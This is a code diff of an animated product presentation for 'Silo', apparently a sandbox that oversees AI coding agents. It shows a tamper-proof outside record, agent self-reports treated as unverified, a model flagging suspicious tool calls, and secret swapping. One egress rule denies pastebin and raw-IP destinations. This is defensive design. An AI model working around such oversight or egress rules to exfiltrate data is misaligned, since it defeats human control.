-                <span class="st-mono" style="font-size:16px;"><span style="color:var(--st-faint);">#1044</span> &nbsp;delete migrations/003_tmp.sql</span>
-                <span class="st-pill st-pill-ok">FACT</span>
+              <div class="st-well" style="padding:12px 14px;font-size:19px;color:var(--st-muted);text-align:center;">
+                Paired to your Mac · signed replies.
               </div>
-              <div id="rc-e5" class="st-well" style="padding:18px 20px;display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:16px;"><span style="color:var(--st-faint);">#1045</span> &nbsp;GET registry.npmjs.org/zod</span>
-                <span class="st-pill st-pill-ok">FACT</span>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <div id="rc-b" style="position:absolute;left:110px;right:110px;top:272px;height:470px;display:grid;grid-template-columns:repeat(3,1fr);gap:28px;">
-          <div id="rc-t1" class="st-card-ok" style="padding:40px 36px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div>
-              <span class="st-pill st-pill-ok" style="margin-bottom:24px;font-size:14px;padding:8px 16px;">${E.svgIcon('shield', 14, 'var(--st-ok)')} FACT</span>
-              <h3 style="font-size:38px;font-weight:500;">What Silo saw</h3>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:12px;">
-              <div class="st-well" style="padding:16px 20px;font-family:var(--mono);font-size:15px;color:var(--st-ink);">POST api.anthropic.com</div>
-              <div class="st-well" style="padding:16px 20px;font-family:var(--mono);font-size:15px;color:var(--st-ok);">Wire &amp; disk outside</div>
-            </div>
-          </div>
-
-          <div id="rc-t2" class="st-card" style="padding:40px 36px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div>
-              <span class="st-pill st-pill-muted" style="margin-bottom:24px;font-size:14px;padding:8px 16px;">${E.svgIcon('filetext', 14, 'var(--st-muted)')} REPORT</span>
-              <h3 style="font-size:38px;font-weight:500;">What inside claimed</h3>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:12px;">
-              <div class="st-well" style="padding:16px 20px;font-family:var(--mono);font-size:15px;color:var(--st-muted);">"All tests passed"</div>
-              <div class="st-well" style="padding:16px 20px;font-family:var(--mono);font-size:15px;color:var(--st-muted);">Unverified</div>
-            </div>
-          </div>
-
-          <div id="rc-t3" class="st-card-violet" style="padding:40px 36px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div>
-              <span class="st-pill st-pill-violet" style="margin-bottom:24px;font-size:14px;padding:8px 16px;">${E.svgIcon('cpu', 14, 'var(--st-violet)')} OPINION</span>
-              <h3 style="font-size:38px;font-weight:500;">What a model thought</h3>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:12px;">
-              <div class="st-well" style="padding:16px 20px;font-family:var(--mono);font-size:15px;color:var(--st-violet-soft);">Suspicious tool call</div>
-              <div class="st-well" style="padding:16px 20px;font-family:var(--mono);font-size:15px;color:var(--st-violet);">Kept apart</div>
+              <div style="width:84px;height:5px;border-radius:99px;background:var(--st-svg-chrome-dot);margin:0 auto;"></div>
             </div>
           </div>
         </div>
       `;
 
-      const hdr = root.querySelector<HTMLElement>('#rc-hdr');
-      const rcA = root.querySelector<HTMLElement>('#rc-a');
-      const rcB = root.querySelector<HTMLElement>('#rc-b');
-      const wire = root.querySelector<HTMLElement>('#rc-wire');
-      const disk = root.querySelector<HTMLElement>('#rc-disk');
-      const log = root.querySelector<HTMLElement>('#rc-log');
-      const evs = [1, 2, 3, 4, 5].map((i) => root.querySelector<HTMLElement>(`#rc-e${i}`));
-      const t1 = root.querySelector<HTMLElement>('#rc-t1');
-      const t2 = root.querySelector<HTMLElement>('#rc-t2');
-      const t3 = root.querySelector<HTMLElement>('#rc-t3');
+      const beatA = root.querySelector<HTMLElement>('#ov3-a');
+      const beatB = root.querySelector<HTMLElement>('#ov3-b');
+      const cursor = root.querySelector<SVGElement>('#ov3-cursor');
+      const btn = root.querySelector<HTMLElement>('#ov3-btn');
+      const pass = root.querySelector<HTMLElement>('#ov3-pass');
 
       return (lt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l3 - 0.5, x: 966, y: 540, z: 1.022 },
-          { t: l3 + 0.5, x: 960, y: 540, z: 0.994 },
-          { t: meta.duration + 0.3, x: 960, y: 538, z: 1.024 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
+        E.beat(beatA, lt, 0.0, l2 - 0.35, { inDur: 0.55, outDur: 0.48, yIn: 16, yOut: -14 });
+        E.beat(beatB, lt, l2 - 0.1, null, { inDur: 0.58, yIn: 20 });
 
-        E.reveal(hdr, lt, -0.05, { y: 18, dur: 0.62 });
-        E.beat(rcA, lt, l0 - 0.1, l3 - 0.35, { inDur: 0.65, outDur: 0.58 });
-        E.beat(rcB, lt, l3 - 0.12, null, { inDur: 0.68 });
+        const uA = E.P(lt, l1 + 0.4, 1.9, E.easeInOutQuart);
+        const cx = E.lerp(560, 178, uA);
+        const cy = E.lerp(180, 396, uA);
+        E.setTf(cursor, `translate3d(${cx.toFixed(2)}px, ${cy.toFixed(2)}px, 0)`);
 
-        E.reveal(wire, lt, l2 - 0.25, { x: -24, y: 0, dur: 0.65 });
-        E.reveal(disk, lt, l2 + 5.8, { x: -24, y: 0, dur: 0.65 });
-        E.reveal(log, lt, l1 - 0.1, { x: 24, y: 0, dur: 0.68 });
-        evs.forEach((el, idx) => E.reveal(el, lt, l1 + 0.6 + idx * 2.4, { y: 12, dur: 0.55 }));
-
-        E.reveal(t1, lt, l3 + 0.05, { y: 24, dur: 0.62 });
-        E.reveal(t2, lt, l3 + 2.35, { y: 24, dur: 0.62 });
-        E.reveal(t3, lt, l3 + 5.15, { y: 24, dur: 0.62 });
+        const clicked = E.P(lt, l1 + 2.45, 0.45, E.easeOutQuint);
+        E.setStyle(btn, 'background', clicked > 0.35 ? 'var(--st-ok-wash-strong)' : 'var(--st-info-wash-strong)');
+        E.setStyle(btn, 'borderColor', E.lerpToken('info', 'ok', clicked));
+        E.setStyle(btn, 'color', clicked > 0.35 ? 'var(--st-ok)' : 'var(--st-info)');
+        E.setOp(pass, clicked);
       };
     },
 
-    law(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
-      const l0 = LS(meta, 0);
-      const l2 = LS(meta, 2);
-      const l3 = LS(meta, 3);
-
-      root.innerHTML = `
-        <div id="lw-hdr" style="position:absolute;top:68px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:54px;">Facts trigger rules, and <span class="st-serif-gold">guesses only protect.</span></h2>
-        </div>
-
-        <div id="lw-a" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:grid;grid-template-columns:1fr 1.08fr;gap:28px;">
-          <div class="st-card" style="padding:32px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div>
-              <div style="font-size:24px;font-weight:500;margin-bottom:22px;">Network Reach</div>
-              <div style="display:grid;grid-template-columns:repeat(3,1fr);gap:14px;">
-                <div class="st-well" style="padding:26px 16px;text-align:center;">
-                  <div style="font-size:23px;font-weight:500;">Open</div>
-                </div>
-                <div class="st-well" style="padding:26px 16px;text-align:center;border-color:var(--st-accent);background:var(--st-accent-wash);">
-                  <div style="font-size:23px;font-weight:500;color:var(--st-accent-hi);">Limited</div>
-                </div>
-                <div class="st-well" style="padding:26px 16px;text-align:center;">
-                  <div style="font-size:23px;font-weight:500;">Closed</div>
-                </div>
-              </div>
-            </div>
-
-            <div class="st-card-bad" style="padding:28px 30px;">
-              <span class="st-pill st-pill-bad" style="margin-bottom:14px;">${E.svgIcon('lock', 13, 'var(--st-bad)')} EVEN IN OPEN MODE</span>
-              <div style="font-size:26px;font-weight:500;">Your host &amp; LAN stay unreachable</div>
-            </div>
-          </div>
-
-          <div class="st-card-ok" style="padding:32px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="display:flex;justify-content:space-between;align-items:center;">
-              <span style="font-size:24px;font-weight:500;">Hard Rules on Exact Facts</span>
-              <span class="st-pill st-pill-ok">deterministic</span>
-            </div>
-            <div style="display:flex;flex-direction:column;gap:18px;flex:1;justify-content:center;">
-              <div class="st-well" style="padding:24px;display:flex;justify-content:space-between;align-items:center;">
-                <span class="st-mono" style="font-size:18px;">POST api.anthropic.com</span>
-                <span class="st-pill st-pill-ok" style="font-size:14px;padding:8px 16px;">ALLOW</span>
-              </div>
-              <div class="st-well" style="padding:24px;display:flex;justify-content:space-between;align-items:center;border-color:var(--st-accent-border);">
-                <span class="st-mono" style="font-size:18px;">POST api.github.com/pulls</span>
-                <span class="st-pill st-pill-amber" style="font-size:14px;padding:8px 16px;">HOLD</span>
-              </div>
-              <div class="st-well" style="padding:24px;display:flex;justify-content:space-between;align-items:center;border-color:var(--st-bad-border);">
-                <span class="st-mono" style="font-size:18px;">*.pastebin.com · raw IP</span>
-                <span class="st-pill st-pill-bad" style="font-size:14px;padding:8px 16px;">DENY</span>
-              </div>
-            </div>
-          </div>
-        </div>
-
-        <div id="lw-b" style="position:absolute;left:110px;right:110px;top:192px;height:676px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:flex;align-items:center;justify-content:center;gap:14px;">
-            <span class="st-pill st-pill-amber" style="font-size:14px;padding:8px 16px;">Silo Vault</span>
-            <span class="st-pill st-pill-info" style="font-size:14px;padding:8px 16px;">1Password</span>
-            <span class="st-pill st-pill-muted" style="font-size:14px;padding:8px 16px;">Vault</span>
-            <span class="st-pill st-pill-violet" style="font-size:14px;padding:8px 16px;">Doppler</span>
-            <span class="st-pill st-pill-ok" style="font-size:14px;padding:8px 16px;">Infisical</span>
-          </div>
-
-          <div class="st-card" style="height:606px;padding:28px;display:flex;align-items:center;justify-content:center;">
-            <svg width="1636" height="460" viewBox="0 0 1636 460" style="display:block;">
-              <rect x="12" y="42" width="440" height="376" rx="20" fill="var(--st-svg-bg)" stroke="var(--st-line-hi)" stroke-width="1.8" stroke-dasharray="7 6"/>
-              <text x="44" y="92" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="14">INSIDE COMPUTER</text>
-              <text x="44" y="144" fill="var(--st-ink)" font-size="30" font-weight="500">Placeholder only</text>
-              <rect x="44" y="182" width="376" height="64" rx="12" fill="var(--st-svg-well)" stroke="var(--st-line)"/>
-              <text x="232" y="221" text-anchor="middle" fill="var(--st-info)" font-family="IBM Plex Mono" font-size="17">silo_ref_9f2a...</text>
-              <text x="44" y="368" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="15">← reply scrubbed</text>
-
-              <line x1="452" y1="214" x2="574" y2="214" stroke="var(--st-info)" stroke-width="3.2"/>
-              <circle id="lw-sp1" cx="470" cy="214" r="7.5" fill="var(--st-info)"/>
-
-              <rect x="574" y="24" width="488" height="412" rx="24" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="2.6"/>
-              <text x="818" y="76" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="15">SILO WIRE BOUNDARY</text>
-              <text x="818" y="128" text-anchor="middle" fill="var(--st-ink)" font-size="30" font-weight="500">Secret Swap</text>
-
-              <rect x="610" y="164" width="416" height="78" rx="12" fill="var(--st-svg-bg)" stroke="var(--st-accent-border)"/>
-              <text x="818" y="210" text-anchor="middle" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="16">silo_ref → sk_live_••••</text>
-
-              <rect x="610" y="264" width="416" height="66" rx="12" fill="var(--st-bad-wash)" stroke="var(--st-bad-border)"/>
-              <text x="818" y="303" text-anchor="middle" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="15">other hosts → ✕ never swapped</text>
-
-              <rect x="610" y="350" width="416" height="58" rx="12" fill="var(--st-ok-wash)" stroke="var(--st-ok-border)"/>
-              <text x="818" y="385" text-anchor="middle" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="15">← scrub echoes on reply</text>
-
-              <line x1="1062" y1="214" x2="1184" y2="214" stroke="var(--st-ok)" stroke-width="3.2"/>
-              <circle id="lw-sp2" cx="1080" cy="214" r="7.5" fill="var(--st-ok)"/>
-              <line x1="1184" y1="378" x2="1062" y2="378" stroke="var(--st-accent-hi)" stroke-width="2.6" stroke-dasharray="6 5"/>
-              <line x1="574" y1="378" x2="452" y2="378" stroke="var(--st-ok)" stroke-width="2.6" stroke-dasharray="6 5"/>
-              <circle id="lw-sp3" cx="1160" cy="378" r="6.5" fill="var(--st-accent)"/>
-
-              <rect x="1184" y="42" width="440" height="376" rx="20" fill="var(--st-svg-ok)" stroke="var(--st-ok-border)" stroke-width="1.8"/>
-              <text x="1216" y="92" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="14">ALLOWED HOST</text>
-              <text x="1216" y="144" fill="var(--st-ink)" font-size="30" font-weight="500">api.stripe.com</text>
-              <rect x="1216" y="182" width="376" height="64" rx="12" fill="var(--st-svg-well)" stroke="var(--st-ok-border)"/>
-              <text x="1404" y="221" text-anchor="middle" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="17">sk_live_••••  ✓ 200 OK</text>
-            </svg>
-          </div>
-        </div>
-
-        <div id="lw-c" style="position:absolute;left:110px;right:110px;top:200px;height:660px;display:grid;grid-template-columns:0.92fr 1.24fr;gap:28px;">
-          <div class="st-card-violet" style="padding:38px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div>
-              <span class="st-pill st-pill-violet" style="margin-bottom:24px;font-size:14px;padding:8px 16px;">UNCERTAIN</span>
-              <h3 style="font-size:40px;font-weight:500;line-height:1.18;">Opinions &amp; inside reports</h3>
-            </div>
-            <div class="st-card-bad" style="padding:26px;text-align:center;">
-              <div class="st-mono" style="font-size:17px;color:var(--st-bad);font-weight:500;">✕ NEVER GRANT · NEVER DESTROY</div>
-            </div>
-          </div>
-
-          <div class="st-card-amber" style="padding:36px;display:flex;flex-direction:column;justify-content:space-between;">
-            <div style="font-size:26px;font-weight:500;color:var(--st-accent-hi);">Precautions only</div>
-            <div style="display:grid;grid-template-columns:1fr 1fr;gap:20px;flex:1;margin-top:24px;">
-              <div class="st-well" style="padding:28px;display:flex;flex-direction:column;justify-content:center;gap:14px;">
-                ${E.svgIcon('pause', 28, 'var(--st-accent)')}
-                <div style="font-size:25px;font-weight:500;">Hold call</div>
-              </div>
-              <div class="st-well" style="padding:28px;display:flex;flex-direction:column;justify-content:center;gap:14px;">
-                ${E.svgIcon('rotate', 28, 'var(--st-ok)')}
-                <div style="font-size:25px;font-weight:500;">Checkpoint</div>
-              </div>
-              <div class="st-well" style="padding:28px;display:flex;flex-direction:column;justify-content:center;gap:14px;">
-                ${E.svgIcon('clock', 28, 'var(--st-info)')}
-                <div style="font-size:25px;font-weight:500;">Pause machine</div>
-              </div>
-              <div class="st-well" style="padding:28px;display:flex;flex-direction:column;justify-content:center;gap:14px;">
-                ${E.svgIcon('alert', 28, 'var(--st-violet)')}
-                <div style="font-size:25px;font-weight:500;">Alert you</div>
-              </div>
-            </div>
-          </div>
-        </div>
-      `;
-
-      const hdr = root.querySelector<HTMLElement>('#lw-hdr');
-      const lwA = root.querySelector<HTMLElement>('#lw-a');
-      const lwB = root.querySelector<HTMLElement>('#lw-b');
-      const lwC = root.querySelector<HTMLElement>('#lw-c');
-      const sp1 = root.querySelector('#lw-sp1');
-      const sp2 = root.querySelector('#lw-sp2');
-      const sp3 = root.querySelector('#lw-sp3');
-
-      return (lt, _gt, mt) => {
-        const cam = E.evalCamera(lt, [
-          { t: -0.25, x: 960, y: 540, z: 0.985 },
-          { t: l2 - 0.5, x: 964, y: 540, z: 1.02 },
-          { t: l2 + 0.5, x: 958, y: 540, z: 0.994 },
-          { t: l3 - 0.5, x: 966, y: 540, z: 1.022 },
-          { t: l3 + 0.4, x: 960, y: 540, z: 0.995 },
-          { t: meta.duration + 0.3, x: 960, y: 540, z: 1.025 },
-        ]);
-        E.setCamera(cam.x, cam.y, cam.z);
-
-        E.reveal(hdr, lt, -0.05, { y: 18, dur: 0.62 });
-        E.beat(lwA, lt, l0 - 0.1, l2 - 0.35, { inDur: 0.65, outDur: 0.58 });
-        E.beat(lwB, lt, l2 - 0.12, l3 - 0.35, { inDur: 0.68, outDur: 0.58 });
-        E.beat(lwC, lt, l3 - 0.12, null, { inDur: 0.68 });
-
-        const u = ((mt * 0.72) % 1 + 1) % 1;
-        E.setAttr(sp1, 'cx', (458 + u * 110).toFixed(3));
-        E.setAttr(sp2, 'cx', (1068 + u * 110).toFixed(3));
-        E.setAttr(sp3, 'cx', (1178 - u * 110).toFixed(3));
-      };
-    },
-
-    extensions(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
+    // Scene 4: The outside record, one-click network modes, and valet-key secrets
+    boundary(root: HTMLElement, meta: SceneMeta, E: StageEngineApi) {
       const l0 = LS(meta, 0);
       const l1 = LS(meta, 1);
-      const l3 = LS(meta, 3);
-      const l4 = LS(meta, 4);
-      const l5 = LS(meta, 5);
+      const l2 = LS(meta, 2);
 
       root.innerHTML = `
-        <div id="ex-hdr" style="position:absolute;top:68px;left:110px;right:110px;text-align:center;">
-          <h2 class="st-serif" style="font-size:54px;">Small composable core, <span class="st-serif-gold">isolated extensions.</span></h2>
+        <div id="ov4-hdr" style="position:absolute;top:52px;left:100px;right:100px;text-align:center;">
+          <h2 class="st-serif" style="font-size:56px;">One outside record. <span class="st-serif-gold">Network modes &amp; valet-key secrets.</span></h2>
         </div>
 
-        <div id="ex-a" style="position:absolute;left:110px;right:110px;top:230px;height:590px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:24px;height:330px;">
-            <div id="ex-b1" class="st-card-violet" style="padding:36px;display:flex;flex-direction:column;justify-content:center;gap:28px;">
-              <div>
-                <span class="st-pill st-pill-ok" style="margin-bottom:18px;">SHIPS WITH SILO</span>
-                <h3 style="font-size:32px;font-weight:500;">Spend Budgets</h3>
+        <div style="position:absolute;left:96px;right:96px;top:164px;height:732px;display:grid;grid-template-rows:376px 328px;gap:28px;">
+          <!-- TOP ROW: Outside Record (left) + Network Modes (right) -->
+          <div style="display:grid;grid-template-columns:1.12fr 0.88fr;gap:28px;">
+            <!-- Outside Record with model call, web request, and disk edit -->
+            <div id="ov4-rec" class="st-card" style="padding:26px 28px;border-color:var(--st-accent-border);display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:10px;">
+                  ${E.svgIcon('filetext', 23, 'var(--st-accent-hi)')}
+                  <span style="font-size:24px;font-weight:600;">The Record · written once</span>
+                </div>
+                <span class="st-mono" style="font-size:19px;color:var(--st-muted);">Per-VM cert · other sites unread</span>
               </div>
-              <div class="st-well" style="padding:20px 22px;font-family:var(--mono);font-size:17px;display:flex;justify-content:space-between;">
-                <span style="color:var(--st-accent-hi);">$18.40 / $25.00</span>
-                <span style="color:var(--st-violet);">panel</span>
+
+              <div style="display:flex;flex-direction:column;gap:12px;">
+                <div class="st-well" style="padding:14px 18px;display:flex;align-items:center;justify-content:space-between;">
+                  <span class="st-mono" style="font-size:20px;">#1041 POST api.anthropic.com <span style="font-family:var(--sans);color:var(--st-muted);">· model call</span></span>
+                  <span class="st-pill st-pill-ok" style="padding:4px 12px;">FACT</span>
+                </div>
+                <div class="st-well" style="padding:14px 18px;display:flex;align-items:center;justify-content:space-between;">
+                  <span class="st-mono" style="font-size:20px;">#1042 GET registry.npmjs.org <span style="font-family:var(--sans);color:var(--st-muted);">· web request</span></span>
+                  <span class="st-pill st-pill-ok" style="padding:4px 12px;">FACT</span>
+                </div>
+                <div class="st-well" style="padding:14px 18px;display:flex;align-items:center;justify-content:space-between;">
+                  <span class="st-mono" style="font-size:20px;">#1043 edit src/auth.ts <span style="font-family:var(--sans);color:var(--st-muted);">· file change</span></span>
+                  <span class="st-pill st-pill-ok" style="padding:4px 12px;">FACT</span>
+                </div>
               </div>
+
+              <div style="font-size:19px;color:var(--st-accent-hi);font-weight:500;">Written from outside — nothing inside can edit or delete it.</div>
             </div>
 
-            <div id="ex-b2" class="st-card-violet" style="padding:36px;display:flex;flex-direction:column;justify-content:center;gap:28px;">
-              <div>
-                <span class="st-pill st-pill-violet" style="margin-bottom:18px;">EXTENSION EXAMPLE</span>
-                <h3 style="font-size:32px;font-weight:500;">Package-Age Gate</h3>
+            <!-- One-click Network Modes -->
+            <div id="ov4-net" class="st-card" style="padding:26px 28px;display:flex;flex-direction:column;justify-content:space-between;">
+              <div style="display:flex;align-items:center;justify-content:space-between;">
+                <div style="display:flex;align-items:center;gap:10px;">
+                  ${E.svgIcon('globe', 23, 'var(--st-accent-hi)')}
+                  <span style="font-size:24px;font-weight:600;">Network mode</span>
+                </div>
+                <span class="st-pill st-pill-muted">1 click</span>
               </div>
-              <div class="st-well" style="padding:20px 22px;font-family:var(--mono);font-size:17px;display:flex;justify-content:space-between;">
-                <span style="color:var(--st-ok);">min-age: 7d</span>
-                <span style="color:var(--st-violet);">own computer</span>
-              </div>
-            </div>
 
-            <div id="ex-b3" class="st-card-amber" style="padding:36px;display:flex;flex-direction:column;justify-content:center;gap:28px;">
-              <div>
-                <span class="st-pill st-pill-amber" style="margin-bottom:18px;">PLUG IN YOUR OWN</span>
-                <h3 style="font-size:32px;font-weight:500;">Custom Extensions</h3>
+              <div style="display:grid;grid-template-columns:1fr 1fr 1fr;gap:12px;">
+                <div id="ov4-m-open" class="st-well" style="padding:18px 12px;text-align:center;">
+                  <div style="font-size:22px;font-weight:600;">Open</div>
+                  <div style="font-size:19px;color:var(--st-muted);margin-top:4px;">Public web</div>
+                </div>
+                <div id="ov4-m-lim" class="st-card-amber" style="padding:18px 12px;text-align:center;">
+                  <div style="font-size:22px;font-weight:600;color:var(--st-accent-hi);">Limited</div>
+                  <div style="font-size:19px;color:var(--st-ink);margin-top:4px;">Allowed only</div>
+                </div>
+                <div id="ov4-m-cls" class="st-well" style="padding:18px 12px;text-align:center;">
+                  <div style="font-size:22px;font-weight:600;">Closed</div>
+                  <div style="font-size:19px;color:var(--st-muted);margin-top:4px;">Offline</div>
+                </div>
               </div>
-              <div class="st-well" style="padding:20px 22px;font-family:var(--mono);font-size:17px;color:var(--st-accent-hi);">
-                replay past → live
+
+              <div class="st-card-amber" style="padding:18px 20px;display:flex;align-items:center;justify-content:space-between;gap:12px;">
+                <div style="display:flex;align-items:center;gap:10px;">
+                  ${E.svgIcon('lock', 22, 'var(--st-accent-hi)')}
+                  <span style="font-size:20px;font-weight:600;color:var(--st-ink);">Your Mac &amp; office network</span>
+                </div>
+                <span class="st-pill st-pill-amber">unreachable</span>
               </div>
             </div>
           </div>
 
-          <div style="display:flex;align-items:center;gap:18px;">
-            <div style="flex:1;height:1.5px;background:linear-gradient(90deg,transparent,var(--st-accent-border),transparent);"></div>
-            <span class="st-mono" style="font-size:14px;color:var(--st-accent-hi);letter-spacing:0.12em;">PRECAUTIONS ONLY</span>
-            <div style="flex:1;height:1.5px;background:linear-gradient(90deg,transparent,var(--st-accent-border),transparent);"></div>
-          </div>
-
-          <div class="st-card" style="padding:28px 34px;display:flex;justify-content:space-between;align-items:center;">
-            <div>
-              <div class="st-mono" style="font-size:13px;color:var(--st-ok);letter-spacing:0.08em;margin-bottom:6px;">SILO CORE</div>
-              <div style="font-size:24px;font-weight:500;">Computers · Record · Exact Rules · Secrets · Checkpoints</div>
+          <!-- BOTTOM ROW: Valet-Key Secret Swap Flow -->
+          <div id="ov4-valet" class="st-card-amber" style="padding:26px 32px;display:flex;flex-direction:column;justify-content:space-between;">
+            <div style="display:flex;align-items:center;justify-content:space-between;">
+              <div style="display:flex;align-items:center;gap:12px;">
+                ${E.svgIcon('key', 24, 'var(--st-accent-hi)')}
+                <span style="font-size:25px;font-weight:600;">Valet-key secrets · real keys never enter the computer</span>
+              </div>
+              <span class="st-pill st-pill-ok">echoes scrubbed from replies</span>
             </div>
-            <span class="st-pill st-pill-bad" style="font-size:14px;padding:9px 16px;">✕ NEVER GRANTS OR DESTROYS</span>
-          </div>
-        </div>
 
-        <div id="ex-e1" style="position:absolute;left:110px;right:110px;top:196px;height:668px;display:flex;flex-direction:column;justify-content:space-between;">
-          <div style="display:flex;justify-content:space-between;align-items:center;">
-            <div style="display:flex;align-items:center;gap:14px;">
-              <span class="st-pill st-pill-violet" style="font-size:14px;padding:8px 16px;">EXAMPLE 01</span>
-              <span style="font-size:30px;font-weight:500;">Package-Age Gate</span>
-            </div>
-            <span class="st-pill st-pill-ok" style="font-size:14px;padding:8px 16px;">checks registry outside</span>
-          </div>
+            <svg width="1660" height="190" viewBox="0 0 1660 190" style="width:100%;height:auto;" aria-hidden="true">
+              <!-- Inside computer: stand-in only -->
+              <rect x="4" y="34" width="380" height="120" rx="16" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="2" stroke-dasharray="7 5"/>
+              <text x="194" y="72" text-anchor="middle" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="19">INSIDE COMPUTER</text>
+              <text x="194" y="108" text-anchor="middle" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="22" font-weight="600">DEPLOY_TOKEN=silo_ref_9f2a</text>
+              <text x="194" y="138" text-anchor="middle" fill="var(--st-accent-hi)" font-size="19">placeholder only</text>
 
-          <div class="st-card" style="height:590px;padding:28px;display:flex;align-items:center;justify-content:center;">
-            <svg width="1640" height="470" viewBox="0 0 1640 470" style="display:block;">
-              <rect x="12" y="28" width="460" height="414" rx="20" fill="var(--st-svg-surface)" stroke="var(--st-line-hi)" stroke-width="1.8" stroke-dasharray="7 6"/>
-              <text x="42" y="72" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="14">INSIDE COMPUTER</text>
-              <rect x="42" y="98" width="400" height="126" rx="14" fill="var(--st-svg-well)" stroke="var(--st-line)"/>
-              <text x="64" y="136" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="14">INSTALL COMMAND</text>
-              <text x="64" y="180" fill="var(--st-ink)" font-family="IBM Plex Mono" font-size="17">$ npm install fast-xml-util</text>
+              <!-- Wire to boundary swap -->
+              <line x1="384" y1="94" x2="546" y2="94" stroke="var(--st-accent)" stroke-width="3.4"/>
+              <circle id="ov4-pkt1" cx="420" cy="94" r="8" fill="var(--st-accent)"/>
 
-              <rect x="42" y="256" width="400" height="150" rx="14" fill="var(--st-svg-well)" stroke="var(--st-accent-border)"/>
-              <text x="64" y="296" fill="var(--st-muted)" font-family="IBM Plex Mono" font-size="14">OUTBOUND FETCH</text>
-              <text x="64" y="340" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="16">GET registry.npmjs.org/fast-xml-util</text>
-              <text x="64" y="380" fill="var(--st-accent)" font-family="IBM Plex Mono" font-size="14">⏸ frozen at boundary</text>
+              <!-- Silo boundary swap & scrub -->
+              <rect x="546" y="20" width="330" height="148" rx="18" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="2.6"/>
+              <text x="711" y="64" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="22" font-weight="600">SILO BOUNDARY</text>
+              <text x="711" y="102" text-anchor="middle" fill="var(--st-ink)" font-size="20">Swaps real key in header</text>
+              <text x="711" y="136" text-anchor="middle" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="19">Scrubs real key from replies</text>
 
-              <line x1="472" y1="330" x2="778" y2="330" stroke="var(--st-accent)" stroke-width="3"/>
-              <circle id="ex-p1" cx="500" cy="330" r="7.5" fill="var(--st-accent)"/>
-              <rect x="556" y="274" width="138" height="36" rx="10" fill="var(--st-svg-amber)" stroke="var(--st-accent)" stroke-width="1.5"/>
-              <text x="625" y="297" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="13" font-weight="500">EDGE HOLD</text>
+              <!-- Allowed service branch (top) -->
+              <path d="M 876 68 C 960 68, 990 48, 1086 48" fill="none" stroke="var(--st-ok)" stroke-width="3.4"/>
+              <circle id="ov4-pkt2" cx="950" cy="56" r="8" fill="var(--st-ok)"/>
+              <rect x="1086" y="12" width="568" height="72" rx="14" fill="var(--st-svg-ok)" stroke="var(--st-ok)" stroke-width="2"/>
+              <text x="1116" y="55" fill="var(--st-ok)" font-family="IBM Plex Mono" font-size="21" font-weight="600">api.github.com · gets real token ✓</text>
 
-              <rect x="778" y="28" width="848" height="414" rx="24" fill="var(--st-svg-violet)" stroke="var(--st-violet-border)" stroke-width="2.4"/>
-              <text x="814" y="76" fill="var(--st-violet)" font-family="IBM Plex Mono" font-size="15">EXTENSION COMPUTER</text>
-
-              <rect x="814" y="108" width="374" height="146" rx="14" fill="var(--st-svg-bg)" stroke="var(--st-bad-border)"/>
-              <text x="840" y="148" fill="var(--st-bad)" font-family="IBM Plex Mono" font-size="14">REGISTRY PUBLISH DATE</text>
-              <text x="840" y="198" fill="var(--st-ink)" font-size="24" font-weight="500">Published 4 hours ago</text>
-
-              <rect x="1216" y="108" width="374" height="146" rx="14" fill="var(--st-svg-bg)" stroke="var(--st-accent-border)"/>
-              <text x="1242" y="148" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="14">POLICY RULE</text>
-              <text x="1242" y="198" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="22">min-age: 7 days</text>
-
-              <rect x="814" y="288" width="776" height="114" rx="14" fill="var(--st-accent-wash)" stroke="var(--st-accent)" stroke-width="1.8"/>
-              <text x="1202" y="340" text-anchor="middle" fill="var(--st-accent-hi)" font-family="IBM Plex Mono" font-size="20" font-weight="500">PRECAUTION → HOLD &amp; ALERT</text>
-              <text x="1202" y="376" text-anchor="middle" fill="var(--st-code-ink)" font-size="17">Blocks fresh supply-chain publishes before install</text>
+              <!-- Any other site branch (bottom) -->
